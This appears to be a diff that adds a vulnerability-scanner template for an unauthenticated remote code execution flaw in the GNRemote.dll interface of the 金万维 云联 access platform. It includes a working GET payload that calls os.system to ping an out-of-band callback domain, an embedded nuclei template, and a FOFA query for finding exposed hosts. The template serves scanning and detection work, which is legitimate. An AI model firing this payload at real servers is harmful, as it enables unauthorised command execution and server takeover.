@@ -1,0 +1,93 @@
+Id:
+VulnIde: 'vuln-Tss-1096-2'
+Name: '金万维-云联应用系统接入平台 GNRemote.dll 前台RCE漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/GNRemote.dll?GNFunction=CallPython&pyFile=os&pyFunc=system&pyArgu=ping+$oobDomain'
+    Headers: |-
+      matchers: 
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: oob
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: ''
+    OobWaitMs: 10000
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: 'CWE-74'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】0x01 漏洞描述
+
+  金万维-云联应用系统接入平台 GNRemote.dll接口存在远程命令执行漏洞，未经身份验证的远程攻击者可通过该漏洞在服务器端任意执行代码，写入后门，获取服务器权限，进而控制整个 web 服务器。
+
+
+
+  0x02 漏洞环境
+
+  FOFA语法：title="云联应用系统接入平台"
+
+
+
+
+
+  0x03 漏洞复现
+
+  构造payload发送请求
+
+
+
+
+
+
+
+
+
+  0x04 漏洞修复建议
+
+  建议联系厂商进行处理 
+
+  0x05 工具
+
+
+  id: Jinwanwei-Yunlian-GNRemote-RCE
+
+  info:
+  name: 金万维-云联应用系统接入平台 GNRemote.dll 前台RCE漏洞
+  author: pitaya
+  severity: high
+
+  http:
+  - raw:
+  - |
+  GET /GNRemote.dll?GNFunction=CallPython&pyFile=os&pyFunc=system&pyArgu=ping+{{interactsh-url}} HTTP/1.1
+  Host: {{Hostname}}
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/70.0.3538.77 Safari/537.36
+
+
+  matchers:
+  - type: dsl
+  dsl:
+  - contains(interactsh_protocol, "dns")
+  condition: and
+  【判定依据（反连 OOB）】payload 里的反连域名已替换为引擎变量 `$oobDomain`，只要目标真的发起了外连，反连平台就会留下 DNS 命中——这是代码/命令真的执行了的硬证据，不需要回显。
+  【使用前提】任务里必须配置了反连平台；未配置时 `$oobDomain` 为空串，payload 里的域名会变成空域名（无害），本模版判否。
+  【原语料域名】语料使用占位域名（已替换）
+  【语料来源】xsssql（xsssql/aid-18688）
+Solution: |-
+  禁止把不可信输入交给代码/命令/表达式执行（反序列化、OGNL/SpEL、JNDI 等）；升级受影响组件；在出口侧限制服务器主动外连（可显著降低此类漏洞的可利用性）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
